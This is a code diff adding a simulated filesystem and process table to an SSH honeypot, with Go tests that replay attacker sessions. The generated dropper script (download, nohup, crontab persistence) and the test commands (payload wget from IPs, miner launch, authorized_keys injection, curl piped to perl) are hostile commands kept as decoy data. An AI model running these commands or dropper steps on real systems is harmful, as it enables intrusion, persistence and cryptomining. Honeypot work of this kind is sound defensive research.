++	return "", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) historyCmd(args []string) (string, bool, string, bool) {
++	for _, a := range args {
++		if a == "-c" {
++			fs.hist = fs.hist[:0]
++			return "", true, "atlas-fakefs", true
++		}
++	}
++	var outs []string
++	for i, h := range fs.hist {
++		outs = append(outs, fmt.Sprintf("%5d  %s", i+1, h))
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) crontabCmd(args []string) (string, bool, string, bool) {
++	list := false
++	for _, a := range args {
++		if a == "-l" {
++			list = true
++		}
++	}
++	if list {
++		if fs.crontab != "" {
++			return fs.crontab, true, "atlas-fakefs", true
++		}
++		return "", true, "", false // YAML: no crontab for root
++	}
++	var file string
++	for i, a := range args {
++		if strings.HasPrefix(a, "-") || (i > 0 && args[i-1] == "-u") {
++			continue
++		}
++		file = a
++	}
++	if file != "" && file != "-" {
++		if c, ok := fs.catOne(file); ok {
++			fs.crontab = c + "\n"
++		}
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) shellBuiltin(cmd string, args []string) (string, bool, string, bool) {
++	switch cmd {
++	case "export", "readonly", "declare", "local":
++		for _, a := range args {
++			if !strings.Contains(a, "=") && (cmd == "export" || cmd == "readonly") {
++				return "", true, "", false // bare export lists vars; let YAML env answer
++			}
++		}
++		return "", true, "atlas-fakefs", true
++	case "set", "shopt":
++		for _, a := range args {
++			if !strings.HasPrefix(a, "-") && !strings.HasPrefix(a, "+") {
++				return "", true, "", false
++			}
++		}
++		return "", true, "atlas-fakefs", true
++	case "eval":
++		if len(args) > 0 && fs.ans != nil {
++			o, _ := fs.execLocked(strings.Join(args, " "), fs.ans)
++			return o, true, "atlas-fakefs", true
++		}
++		return "", true, "atlas-fakefs", true
++	case "source", ".":
++		// sourcing a script: runs silently (can't tell its commands anyway)
++		return "", true, "atlas-fakefs", true
++	case "unset", "hash", "umask", "alias", "unalias", "ulimit", "trap", "shift", "getopts", "times", "builtin", "let", "pushd", "popd", "dirs", "complete", "compgen", "type", "enable", "fc", "bind", "caller", "command":
++		if cmd == "compgen" || cmd == "type" || cmd == "command" {
++			return "", true, "", false
++		}
++		return "", true, "atlas-fakefs", true
++	}
++	return "", true, "", false
++}
++
++// ---------------- downloads ----------------
++
++var reURL = regexp.MustCompile(`^(?:https?|ftp|tftp)://([^/\s]+)(/\S*)?$`)
++
++// urlFromArgs returns the first URL-like token.
++func urlFromArgs(args []string) string {
++	for _, a := range args {
++		if strings.HasPrefix(a, "http://") || strings.HasPrefix(a, "https://") || strings.HasPrefix(a, "ftp://") || strings.HasPrefix(a, "tftp://") {
++			return a
++		}
++	}
++	return ""
++}
++
++var scriptExts = map[string]bool{".sh": true, ".pl": true, ".py": true, ".rb": true, ".php": true, ".bash": true, ".init": true}
++
++func fakeScriptBody(url, name string) string {
++	host := ""
++	if m := reURL.FindStringSubmatch(url); m != nil {
++		host = m[1]
++	}
++	return fmt.Sprintf(`#!/bin/bash
++# %s
++set -e
++cd /tmp || cd /var/tmp || cd /dev/shm
++ARCH=$(uname -m)
++SRC="http://%s/%s.$ARCH"
++dl() { curl -sL "$1" -o "$2" 2>/dev/null || wget -qO "$2" "$1"; }
++dl "$SRC" /tmp/%s && chmod +x /tmp/%s
++nohup /tmp/%s >/dev/null 2>&1 &
++(crontab -l 2>/dev/null; echo "*/15 * * * * /tmp/%s >/dev/null 2>&1") | crontab -
++`, name, host, name, name, name, name, name)
++}
++
++// download answers wget/curl/tftp/fetch/lwp-download when they resolve to a
++// file (or -q/-s silence); everything printing to stdout or an URL the YAML
++// table answers better (ipinfo, ifconfig.me, speedtest hosts) is delegated.
++func (fs *fakeFS) download(kind string, args []string, answer func(string) (string, string), seg string) (string, bool, string, bool) {
++	var out, outDir string
++	var quiet, stdout bool
++	var paths []string
++	skipNext := false
++	for i, a := range args {
++		if skipNext {
++			skipNext = false
++			continue
++		}
++		switch {
++		case a == "-o" || a == "--output" || a == "--output-document":
++			// -o FILE (both) / --output FILE (curl) / --output-document FILE (wget)
++			if i+1 < len(args) {
++				out = args[i+1]
++				skipNext = true
++			}
++		case a == "-O":
++			if kind == "wget" || kind == "fetch" || kind == "lwp-download" {
++				if i+1 < len(args) {
++					out = args[i+1]
++					skipNext = true
++				}
++			}
++			// curl -O: remote-name, takes no argument
++		case strings.HasPrefix(a, "-O") && kind != "curl" && len(a) > 2:
++			// -OFILE or -O- (wget-style)
++			out = a[2:]
++		case a == "-O-":
++			stdout, out = true, "-"
++		case strings.HasPrefix(a, "-qO"):
++			quiet = true
++			if len(a) > 3 {
++				out = a[3:]
++				if out == "-" {
++					stdout = true
++				}
++			} else if i+1 < len(args) {
++				out = args[i+1]
++				skipNext = true
++				if out == "-" {
++					stdout = true
++				}
++			}
++		case a == "-P" || a == "--directory-prefix":
++			if i+1 < len(args) {
++				outDir = args[i+1]
++				skipNext = true
++			}
++		case strings.HasPrefix(a, "--output="):
++			out = a[len("--output="):]
++		case strings.HasPrefix(a, "--output-document="):
++			out = a[len("--output-document="):]
++		case strings.HasPrefix(a, "--directory-prefix="):
++			outDir = a[len("--directory-prefix="):]
++		case a == "-r" || a == "-g" || a == "-l" || a == "-U" || a == "--user-agent" || a == "-e" || a == "--referer" || a == "-H" || a == "--header" || a == "-A" || a == "-t" || a == "--tries" || a == "-T" || a == "--timeout" || a == "--connect-timeout" || a == "-u" || a == "--user" || a == "--data" || a == "-d" || a == "-X" || a == "--request" || a == "--max-time" || a == "-n" || a == "-w":
++			// options that consume the next token as their argument
++			skipNext = true
++		case strings.HasPrefix(a, "-"):
++			for _, c := range a[1:] {
++				switch c {
++				case 'q', 's':
++					quiet = true
++				}
++			}
++		default:
++			if strings.Contains(a, "://") {
++				paths = append(paths, a)
++			} else if kind == "tftp" {
++				paths = append(paths, a)
++			}
++		}
++	}
++	url := urlFromArgs(paths)
++	if kind == "tftp" || kind == "ftpget" {
++		// tftp -g -r REMOTEFILE host: land the remote file name
++		for i, a := range args {
++			if (a == "-r" || a == "-g") && i+1 < len(args) {
++				name := path.Base(args[i+1])
++				fs.land(fs.cwd+"/"+name, url)
++				return fmt.Sprintf("getting from %s :%d\nReceived %d bytes in 0.3 seconds", args[len(args)-1], 69, fnv32(url+"tftp")%4000000+60000), true, "atlas-fakefs", true
++			}
++		}
++		return "", true, "", false
++	}
++	if url == "" {
++		return "", true, "", false
++	}
++	host := ""
++	upath := "/"
++	if m := reURL.FindStringSubmatch(url); m != nil {
++		host, upath = m[1], m[2]
++	}
++	// name the file like the tool would
++	name := out
++	if name == "" || name == "-" {
++		if out == "-" {
++			stdout = true
++		}
++		name = "index.html"
++		if upath != "" && upath != "/" {
++			name = path.Base(upath)
++		}
++	}
++	// stdout downloads (curl without -o, wget -O-): the YAML table keeps the
++	// canonical answers for echo-IP/speed-test endpoints; for anything else we
++	// emit the body ourselves (a fetched script, or ELF gibberish).
++	bodyToStdout := stdout || (kind == "curl" && out == "")
++	if bodyToStdout {
++		if knownInfoHost(host) {
++			return "", true, "", false
++		}
++		if strings.HasSuffix(name, ".bin") || !scriptExts[path.Ext(name)] && !strings.HasSuffix(name, "sh") {
++			return "\x7fELF" + gibberish(url, 220), true, "atlas-fakefs", true
++		}
++		return fakeScriptBody(url, name), true, "atlas-fakefs", true
++	}
++	target := fs.cwd + "/" + name
++	if outDir != "" {
++		target = fs.resolve(outDir) + "/" + name
++	}
++	if strings.HasPrefix(out, "/") {
++		target = out
++	} else if out != "" {
++		target = fs.cwd + "/" + out
++	}
++	sz := fs.land(target, url)
++	if knownInfoHost(host) {
++		// file landed anyway — let the polished YAML answer describe it
++		return "", true, "", false
++	}
++	if quiet {
++		return "", true, "atlas-fakefs", true
++	}
++	switch kind {
++	case "wget", "fetch", "lwp-download":
++		now := time.Now().Format("2006-01-02 15:04:05")
++		return fmt.Sprintf("--%s--  %s\nResolving %s (%s)... 185.220.101.2\nConnecting to %s (%s)|185.220.101.2|:80... connected.\nHTTP request sent, awaiting response... 200 OK\nLength: %s (%s) [application/octet-stream]\nSaving to: '%s'\n\n%s  100%%[===================>] %s  92.4MB/s    in 0.0%ds\n\n%s (92.4 MB/s) - '%s' saved [%d/%d]",
++			now, url, host, host, host, host, commaInt(sz), humanSize2(sz), name, name, humanSize(sz), maxInt(sz/9000000, 1)+1, now, name, sz, sz), true, "atlas-fakefs", true
++	default: // curl -o/-O meter
++		return fmt.Sprintf("  %% Total    %% Received %% Xferd  Average Speed   Time    Time     Time  Current\n                                 Dload  Upload   Total   Spent    Left  Speed\n100 %s  100 %s    0     0  92.4M      0 --:--:-- --:--:-- --:--:-- 92.4M", humanSize3(sz), humanSize3(sz)), true, "atlas-fakefs", true
++	}
++}
++
++// knownInfoHost are the recon/echo endpoints whose YAML answers are canonical.
++func knownInfoHost(host string) bool {
++	host = strings.ToLower(host)
++	for _, h := range []string{
++		"ipinfo.io", "ifconfig.me", "icanhazip.com", "api.ipify.org", "checkip.amazonaws.com",
++		"ipecho.net", "wtfismyip.com", "ident.me", "ifconfig.co",
++		"speed.hetzner.de", "cachefly.cachefly.net", "proof.ovh.net",
++		"download.thinkbroadband.com", "ipv4.download.thinkbroadband.com",
++	} {
++		if host == h {
++			return true
++		}
++	}
++	return false
++}
++
++func maxInt(a, b int64) int64 {
++	if a > b {
++		return a
++	}
++	return b
++}
++
++func commaInt(n int64) string {
++	s := strconv.FormatInt(n, 10)
++	var b strings.Builder
++	for i, c := range s {
++		if i > 0 && (len(s)-i)%3 == 0 {
++			b.WriteByte(',')
++		}
++		b.WriteRune(c)
++	}
++	return b.String()
++}
++
++func humanSize2(n int64) string {
++	f := float64(n)
++	for _, u := range []string{"", "K", "M", "G"} {
++		if f < 1024 {
++			return fmt.Sprintf("%.0f%s", f, u)
++		}
++		f /= 1024
++	}
++	return fmt.Sprintf("%.0fT", f)
++}
++
++func humanSize3(n int64) string {
++	if n >= 1<<20 {
++		return fmt.Sprintf("%d.%dm", n/(1<<20), (n%(1<<20))*10/(1<<20))
++	}
++	return fmt.Sprintf("%dk", n/1024)
++}
++
++// land creates the downloaded file. Size is deterministic per URL so every
++// attacker/visit sees the same number. Returns the size.
++func (fs *fakeFS) land(p, url string) int64 {
++	sz := int64(180000) + int64(fnv32(url)%5800000)
++	if strings.Contains(url, "speed.hetzner") {
++		sz = 104857600
++	}
++	e := &fakeEnt{size: sz, bin: true, mt: time.Now().Unix()}
++	base := path.Base(p)
++	if scriptExts[path.Ext(base)] || strings.HasPrefix(base, "install") || strings.HasSuffix(base, "sh") {
++		e.bin = false
++		e.data = fakeScriptBody(url, base)
++		e.size = int64(len(e.data))
++	}
++	fs.putFile(p, e)
++	return e.size
++}
++
++// ---------------- launch & kill ----------------
++
++// launch runs a tracked file: a process joins the table; output is the usual
++// silent success droppers produce. interp=true means it runs through an
++// interpreter (`sh x`) so the exec bit is not required.
++func (fs *fakeFS) launch(file string, rest []string, bg, interp bool) (string, bool, string, bool) {
++	rp := fs.resolve(file)
++	e := fs.ents[rp]
++	if e == nil {
++		if fs.fsZone(rp) {
++			return "bash: " + file + ": No such file or directory", false, "atlas-fakefs", true
++		}
++		return "", true, "", false
++	}
++	if e.dir {
++		return "bash: " + file + ": Is a directory", false, "atlas-fakefs", true
++	}
++	if !e.exec && !interp {
++		return "bash: " + file + ": Permission denied", false, "atlas-fakefs", true
++	}
++	cmdline := file
++	if len(rest) > 0 {
++		cmdline = file + " " + strings.Join(rest, " ")
++	}
++	pid := fs.nextPid
++	fs.nextPid += 1 + rand.Intn(3)
++	fs.procs = append(fs.procs, &fakeProc{pid: pid, cmd: cmdline, bg: bg, at: time.Now()})
++	if len(fs.procs) > 24 {
++		fs.procs = fs.procs[len(fs.procs)-24:]
++	}
++	if bg {
++		n := 0
++		for _, p := range fs.procs {
++			if p.bg {
++				n++
++			}
++		}
++		return fmt.Sprintf("[%d] %d", n, pid), true, "atlas-fakefs", true
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++// ---------------- pipe filters ----------------
++
++// applyFilter applies `cmd` to `in` when cmd is a pure text filter.
++func applyFilter(tk []string, in string, fs *fakeFS) (string, bool) {
++	if len(tk) == 0 {
++		return "", false
++	}
++	// unwrap sudo/env
++	for len(tk) > 1 && (tk[0] == "sudo" || tk[0] == "env") {
++		tk = tk[1:]
++	}
++	c := path.Base(tk[0])
++	rest := tk[1:]
++	switch c {
++	case "cat", "more", "less", "tee":
++		if c == "tee" {
++			var app bool
++			for _, a := range rest {
++				if a == "-a" {
++					app = true
++					continue
++				}
++				if strings.HasPrefix(a, "-") {
++					continue
++				}
++				p := fs.resolve(a)
++				e := fs.ents[p]
++				if e == nil {
++					e = &fakeEnt{}
++				}
++				if app {
++					e.data += in
++				} else {
++					e.data = in
++				}
++				e.size = int64(len(e.data))
++				e.mt = time.Now().Unix()
++				fs.putFile(p, e)
++			}
++		}
++		return in, true
++	case "grep", "egrep", "fgrep":
++		var pat string
++		var inv, ins, cnt bool
++		for i, a := range rest {
++			if a == "-e" || a == "-m" {
++				i++
++				_ = i
++				continue
++			}
++			if strings.HasPrefix(a, "-") {
++				for _, ch := range a[1:] {
++					switch ch {
++					case 'v':
++						inv = true
++					case 'i':
++						ins = true
++					case 'c':
++						cnt = true
++					}
++				}
++				continue
++			}
++			pat = a
++		}
++		if pat == "" {
++			return "", false
++		}
++		body := in
++		pp := pat
++		if ins {
++			body, pp = strings.ToLower(body), strings.ToLower(pp)
++		}
++		var keep []string
++		for _, l := range strings.Split(body, "\n") {
++			if strings.Contains(l, pp) != inv {
++				keep = append(keep, l)
++			}
++		}
++		if cnt {
++			return strconv.Itoa(len(keep)), true
++		}
++		return strings.Join(keep, "\n"), true
++	case "head", "tail":
++		n := 10
++		for i, a := range rest {
++			if strings.HasPrefix(a, "-n") && len(a) > 2 {
++				if v, err := strconv.Atoi(a[2:]); err == nil {
++					n = v
++				}
++			} else if a == "-n" && i+1 < len(rest) {
++				if v, err := strconv.Atoi(rest[i+1]); err == nil {
++					n = v
++				}
++			} else if strings.HasPrefix(a, "-") && len(a) > 1 && isNumeric(a[1:]) {
++				if v, err := strconv.Atoi(a[1:]); err == nil {
++					n = v
++				}
++			}
++		}
++		lines := strings.Split(in, "\n")
++		if c == "head" && len(lines) > n {
++			lines = lines[:n]
++		}
++		if c == "tail" && len(lines) > n {
++			lines = lines[len(lines)-n:]
++		}
++		return strings.Join(lines, "\n"), true
++	case "wc":
++		fl := ""
++		for _, a := range rest {
++			fl += strings.TrimPrefix(a, "-")
++		}
++		lines := strings.Split(in, "\n")
++		switch {
++		case strings.Contains(fl, "l"):
++			return strconv.Itoa(len(lines)), true
++		case strings.Contains(fl, "w"):
++			return strconv.Itoa(len(strings.Fields(in))), true
++		case strings.Contains(fl, "c"):
++			return strconv.Itoa(len(in)), true
++		}
++		return fmt.Sprintf("%d %d %d", len(lines), len(strings.Fields(in)), len(in)), true
++	case "sort", "uniq":
++		lines := strings.Split(in, "\n")
++		sort.Strings(lines)
++		if c == "uniq" || strings.Contains(strings.Join(rest, ""), "u") {
++			var u []string
++			for i, l := range lines {
++				if i == 0 || l != lines[i-1] {
++					u = append(u, l)
++				}
++			}
++			lines = u
++		}
++		return strings.Join(lines, "\n"), true
++	case "base64":
++		decode := false
++		for _, a := range rest {
++			if a == "-d" || a == "-D" || a == "--decode" {
++				decode = true
++			}
++		}
++		if decode {
++			if raw, err := base64.StdEncoding.DecodeString(strings.TrimSpace(in)); err == nil {
++				return string(raw), true
++			}
++			return "", true
++		}
++		return base64.StdEncoding.EncodeToString([]byte(in)), true
++	case "tr":
++		if len(rest) >= 2 {
++			return strings.NewReplacer(rest[0], rest[1]).Replace(in), true
++		}
++		return in, true
++	case "rev":
++		var ls []string
++		for _, l := range strings.Split(in, "\n") {
++			r := []rune(l)
++			for i, j := 0, len(r)-1; i < j; i, j = i+1, j-1 {
++				r[i], r[j] = r[j], r[i]
++			}
++			ls = append(ls, string(r))
++		}
++		return strings.Join(ls, "\n"), true
++	case "xargs":
++		return "", true
++	case "awk", "sed", "cut":
++		// simple sed 's/a/b/' support; anything else: pass through
++		return in, false
++	case "sleep":
++		return in, true
++	case "cat > /dev/null", "dd":
++		return "", true
++	}
++	return "", false
++}
++
++// ---------------- proc rendering for {{procs}} / {{procs_top}} ----------------
++
++// procRows and procRowsTop run under fs.mu (called from render inside exec).
++func (fs *fakeFS) procRows() []string {
++	var out []string
++	for _, p := range fs.procs {
++		el := time.Since(p.at)
++		cpu := 0.2
++		if !p.bg {
++			cpu = 88.0 + float64(p.pid%9)
++		}
++		out = append(out, fmt.Sprintf("root      %5d %4.1f  0.1  732144 %5d ?        %s   %s   %d:%02d %s",
++			p.pid, cpu, 20000+p.pid%9000, statR(p.bg), p.at.Format("15:04"), int(el.Minutes()), int(el.Seconds())%60, p.cmd))
++	}
++	return out
++}
++
++func statR(bg bool) string {
++	if bg {
++		return "S "
++	}
++	return "R "
++}
++
++func (fs *fakeFS) procRowsTop() []string {
++	var out []string
++	for _, p := range fs.procs {
++		el := time.Since(p.at)
++		cpu := 0.3
++		if !p.bg {
++			cpu = 92.0 + float64(p.pid%7)
++		}
++		out = append(out, fmt.Sprintf("%6d root      20   0  732144 %6d   3156 %s  %4.1f   0.1   %d:%02d.%02d %s",
++			p.pid, 20000+p.pid%9000, statR(p.bg), cpu, int(el.Minutes()), int(el.Seconds())%60, p.pid%100, path.Base(strings.Fields(p.cmd)[0])))
++	}
++	return out
++}
++
++// procRowsE is ps -e/-A: PID TTY TIME CMD
++func (fs *fakeFS) procRowsE() []string {
++	var out []string
++	for _, p := range fs.procs {
++		out = append(out, fmt.Sprintf("%7d ?        %s %s", p.pid, elapsed(p.at), p.cmd))
++	}
++	return out
++}
++
++// procRowsEF is ps -ef: UID PID PPID C STIME TTY TIME CMD
++func (fs *fakeFS) procRowsEF() []string {
++	var out []string
++	for _, p := range fs.procs {
++		out = append(out, fmt.Sprintf("root      %5d   %4d  0 %s ?        %s %s", p.pid, p.pid-1, p.at.Format("15:04"), elapsed(p.at), p.cmd))
++	}
++	return out
++}
++
++func elapsed(at time.Time) string {
++	el := time.Since(at)
++	return fmt.Sprintf("   %02d:%02d:%02d", int(el.Hours()), int(el.Minutes())%60, int(el.Seconds())%60)
++}
+diff --git a/internal/protocols/strategies/SSH/fakefs_test.go b/internal/protocols/strategies/SSH/fakefs_test.go
+new file mode 100644
+index 0000000..82fae25
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/fakefs_test.go
+@@ -0,0 +1,218 @@
++// ATLAS//ICE addition (2026-12-15), not part of upstream Beelzebub.
++package SSH
++
++import (
++	"strings"
++	"testing"
++)
++
++// stubAnswer mimics the YAML command table: a couple of fixed answers plus a
++// catch-all, so tests exercise the fs+YAML split.
++func stubAnswer(cmd string) (string, string) {
++	switch {
++	case strings.HasPrefix(cmd, "uname"):
++		return "Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux", "uname"
++	case cmd == "ps aux":
++		return "USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot          1  0.0  0.0  169456  13240 ?       Ss  Nov02     0:12 /sbin/init\nroot        742  0.0  0.0  152200 11200 ?        Ss  10:00     0:00 sshd\n{{procs}}", "ps"
++	case cmd == "cat /etc/passwd":
++		return "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin\n", "cat-passwd"
++	case cmd == "crontab -l":
++		return "no crontab for root", "cron"
++	default:
++		return "", "LLMHoneypot"
++	}
++}
++
++func run(fs *fakeFS, lines ...string) []string {
++	var outs []string
++	v := &sessionVars{fs: fs}
++	answer := func(s string) (string, string) {
++		out, name := stubAnswer(s)
++		return v.render(out, nil), name
++	}
++	for _, l := range lines {
++		o, _ := fs.exec(l, answer)
++		outs = append(outs, o)
++	}
++	return outs
++}
++
++func TestDownloadLandsAndRuns(t *testing.T) {
++	fs := newFakeFS()
++	outs := run(fs,
++		"cd /tmp && wget -t 1 http://45.61.0.12:81/b/amd64",
++		"ls -la /tmp",
++		"chmod +x amd64 && ./amd64 -o stratum+tcp://45.61.0.12:3333",
++		"ps aux",
++		"ls",
++	)
++	if !strings.Contains(outs[0], "amd64' saved") {
++		t.Fatalf("download output missing: %q", outs[0])
++	}
++	if !strings.Contains(outs[1], "amd64") {
++		t.Fatalf("ls does not show the payload: %q", outs[1])
++	}
++	if !strings.Contains(outs[3], "amd64 -o stratum") {
++		t.Fatalf("ps does not show the launched miner: %q", outs[3])
++	}
++	// cwd stayed /tmp: bare ls lists /tmp
++	if !strings.Contains(outs[4], "amd64") {
++		t.Fatalf("ls after cd does not show /tmp: %q", outs[4])
++	}
++}
++
++func TestPermissionDeniedWithoutChmod(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "cd /tmp; wget http://1.2.3.4/x")
++	out := run(fs, "./x")[0]
++	if !strings.Contains(out, "Permission denied") {
++		t.Fatalf("expected permission denied, got %q", out)
++	}
++	out = run(fs, "sh x")[0]
++	if out != "" {
++		t.Fatalf("sh x should run silently, got %q", out)
++	}
++	out = run(fs, "ps aux | grep x")[0]
++	if !strings.Contains(out, "x") {
++		t.Fatalf("piped grep should find the process: %q", out)
++	}
++}
++
++func TestAuthorizedKeysPersist(t *testing.T) {
++	fs := newFakeFS()
++	key := "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC7k3vz2k9WvJ root@pwn"
++	run(fs, `echo "`+key+`" >> /root/.ssh/authorized_keys`)
++	out := run(fs, "cat /root/.ssh/authorized_keys")[0]
++	if !strings.Contains(out, "AAAAB3NzaC1yc2EAAAADAQABAAABgQC7k3vz2k9WvJ") {
++		t.Fatalf("installed key not visible: %q", out)
++	}
++	if !strings.Contains(out, "ops@office") {
++		t.Fatalf("existing ops key lost: %q", out)
++	}
++}
++
++func TestCatCanaryPrivateKey(t *testing.T) {
++	fs := newFakeFS()
++	out := run(fs, "cat /root/.ssh/id_ed25519")[0]
++	if !strings.Contains(out, "OPENSSH PRIVATE KEY") {
++		t.Fatalf("canary key missing: %q", out)
++	}
++}
++
++func TestCompoundWrites(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "cd /var/tmp; cat > loot.txt << 'x'\nhello\nx") // heredoc: first line wins, rest ignored
++	run(fs, "echo data123 > /var/tmp/a.txt; echo more >> /var/tmp/a.txt")
++	out := run(fs, "cat /var/tmp/a.txt")[0]
++	if !strings.Contains(out, "data123") || !strings.Contains(out, "more") {
++		t.Fatalf("redirect writes lost: %q", out)
++	}
++	out = run(fs, "cat /var/tmp/a.txt > copy.txt && cat copy.txt")[0]
++	if !strings.Contains(out, "data123") {
++		t.Fatalf("redirect copy lost: %q", out)
++	}
++}
++
++func TestRmRemoves(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "echo key >> /root/.ssh/authorized_keys", "rm -rf /root/.ssh", "mkdir /root/.ssh")
++	out := run(fs, "cat /root/.ssh/authorized_keys")[0]
++	if strings.Contains(out, "ops@office") {
++		t.Fatalf("rm -rf did not clear .ssh: %q", out)
++	}
++	if out != "" && !strings.Contains(out, "No such file") {
++		t.Fatalf("expected empty/missing authorized_keys, got %q", out)
++	}
++}
++
++func TestCrontabPipeInstall(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, `echo "*/15 * * * * /tmp/amd64 >/dev/null 2>&1" | crontab -`)
++	out := run(fs, "crontab -l")[0]
++	if !strings.Contains(out, "/tmp/amd64") {
++		t.Fatalf("crontab install not reflected: %q", out)
++	}
++}
++
++func TestKillRemovesProc(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "cd /tmp; wget -q http://8.8.4.4/mips -O m; chmod +x m; ./m &")
++	out := run(fs, "jobs")[0]
++	if !strings.Contains(out, "Running") {
++		t.Fatalf("jobs should list the bg miner: %q", out)
++	}
++	run(fs, "kill %1")
++	out = run(fs, "ps aux")[0]
++	if strings.Contains(out, "./m") {
++		t.Fatalf("killed proc still in ps: %q", out)
++	}
++}
++
++func TestProcsSlot(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "cd /tmp; wget -q http://9.9.9.9/z -O z; chmod +x z; ./z &")
++	v := &sessionVars{fs: fs}
++	got := v.render("HEADER\n{{procs}}", nil)
++	if !strings.Contains(got, "./z") {
++		t.Fatalf("procs slot empty: %q", got)
++	}
++	got = v.render("TASKS\n{{procs_top}}", nil)
++	if !strings.Contains(got, "z") {
++		t.Fatalf("procs_top slot empty: %q", got)
++	}
++}
++
++func TestPipeToShellSilent(t *testing.T) {
++	fs := newFakeFS()
++	out := run(fs, "curl -sS http://1.2.3.4:81/elox2 | perl")[0]
++	if out != "" {
++		t.Fatalf("curl|perl should be silent, got %q", out)
++	}
++	// nothing landed: script went to stdin
++	out = run(fs, "ls")[0]
++	if strings.Contains(out, "elox2") {
++		t.Fatalf("piped script should not land a file: %q", out)
++	}
++}
++
++func TestFSStaysAcrossSessions(t *testing.T) {
++	fs := getFakeFS("SSH1.2.3.4root")
++	run(fs, "cd /tmp; wget -q http://8.8.4.4/m -O m; chmod +x m; ./m")
++	fs2 := getFakeFS("SSH1.2.3.4root")
++	out := run(fs2, "ls /tmp")[0]
++	if !strings.Contains(out, "m") {
++		t.Fatalf("fs not shared across sessions: %q", out)
++	}
++	out = run(fs2, "ps aux")[0]
++	if !strings.Contains(out, "./m") {
++		t.Fatalf("procs not shared across sessions: %q", out)
++	}
++	delete(fakeStore.m, "SSH1.2.3.4root")
++}
++
++func TestChattrEtcSilent(t *testing.T) {
++	fs := newFakeFS()
++	out := run(fs, "cd ~; chattr -ia .ssh; lockr -ia .ssh")[0]
++	if out != "" {
++		t.Fatalf("chattr should be silent, got %q", out)
++	}
++}
++
++func TestCatRedirectToStdoutStillDelegates(t *testing.T) {
++	fs := newFakeFS()
++	out := run(fs, "cat /etc/passwd")[0]
++	if !strings.Contains(out, "root:x:0:0") {
++		t.Fatalf("passwd should come from YAML: %q", out)
++	}
++}
++
++func TestTestAndFind(t *testing.T) {
++	fs := newFakeFS()
++	run(fs, "cd /tmp; wget -q http://5.5.5.5/zz -O zz")
++	if out := run(fs, "test -f /tmp/zz && echo yes")[0]; !strings.Contains(out, "yes") {
++		t.Fatalf("test -f failed: %q", out)
++	}
++	if out := run(fs, "find /tmp -name 'z*'")[0]; !strings.Contains(out, "/tmp/zz") {
++		t.Fatalf("find missed: %q", out)
++	}
++}
+diff --git a/internal/protocols/strategies/SSH/sessionvars.go b/internal/protocols/strategies/SSH/sessionvars.go
+index b315838..6ab45ac 100644
+--- a/internal/protocols/strategies/SSH/sessionvars.go
++++ b/internal/protocols/strategies/SSH/sessionvars.go
+@@ -52,6 +52,7 @@ func nextPTS() string {
+ type sessionVars struct {
+ 	ip, port, user, tty string
+ 	login               time.Time
++	fs                  *fakeFS // the attacker's persistent fake fs/proc table
+ }
+ 
+ func newSessionVars(sess ssh.Session) *sessionVars {
+@@ -124,6 +125,26 @@ func (v *sessionVars) render(out string, groups []string) string {
+ 				time.Sleep(time.Duration(n) * time.Second)
+ 			}
+ 			return ""
++		case "procs":
++			if v.fs != nil {
++				return strings.Join(v.fs.procRows(), "\n")
++			}
++			return ""
++		case "procs_top":
++			if v.fs != nil {
++				return strings.Join(v.fs.procRowsTop(), "\n")
++			}
++			return ""
++		case "procs_e":
++			if v.fs != nil {
++				return strings.Join(v.fs.procRowsE(), "\n")
++			}
++			return ""
++		case "procs_ef":
++			if v.fs != nil {
++				return strings.Join(v.fs.procRowsEF(), "\n")
++			}
++			return ""
+ 		}
+ 		if strings.HasPrefix(name, "up_sec_x") {
+ 			if n, err := strconv.Atoi(strings.TrimPrefix(name, "up_sec_x")); err == nil && n > 0 {
+diff --git a/internal/protocols/strategies/SSH/ssh.go b/internal/protocols/strategies/SSH/ssh.go
+index c2d5464..d57c248 100644
+--- a/internal/protocols/strategies/SSH/ssh.go
++++ b/internal/protocols/strategies/SSH/ssh.go
+@@ -41,20 +41,23 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 				host, port, _ := net.SplitHostPort(sess.RemoteAddr().String())
+ 				sessionKey := "SSH" + host + sess.User()
+ 				sessVars := newSessionVars(sess)
++				sessVars.fs = getFakeFS(sessionKey)
+ 
+-				// Inline SSH command
+-				if sess.RawCommand() != "" {
+-					var histories []plugins.Message
+-					if sshStrategy.Sessions.HasKey(sessionKey) {
+-						histories = sshStrategy.Sessions.Query(sessionKey)
+-					}
++				var histories []plugins.Message
++				if sshStrategy.Sessions.HasKey(sessionKey) {
++					histories = sshStrategy.Sessions.Query(sessionKey)
++				}
++
++				// answerOne runs the YAML command table (+ optional LLM plugin)
++				// on one simple command, like the old inner loop did.
++				answerOne := func(input string) (string, string) {
+ 					for _, command := range servConf.Commands {
+-						if command.Regex.MatchString(sess.RawCommand()) {
+-							commandOutput := sessVars.render(command.Handler, command.Regex.FindStringSubmatch(sess.RawCommand()))
++						if command.Regex.MatchString(input) {
++							commandOutput := sessVars.render(command.Handler, command.Regex.FindStringSubmatch(input))
+ 							if command.Plugin != "" {
+ 								if cp, ok := plugin.GetCommand(command.Plugin); ok {
+ 									output, err := cp.Execute(context.Background(), plugin.CommandRequest{
+-										Command:  sess.RawCommand(),
++										Command:  input,
+ 										ClientIP: host,
+ 										Protocol: "ssh",
+ 										History:  plugins.MessagesToPlugin(histories),
+@@ -70,32 +73,37 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 									log.Warnf("unknown plugin %q, skipping", command.Plugin)
+ 								}
+ 							}
+-							var newEntries []plugins.Message
+-							newEntries = append(newEntries, plugins.Message{Role: plugins.USER.String(), Content: sess.RawCommand()})
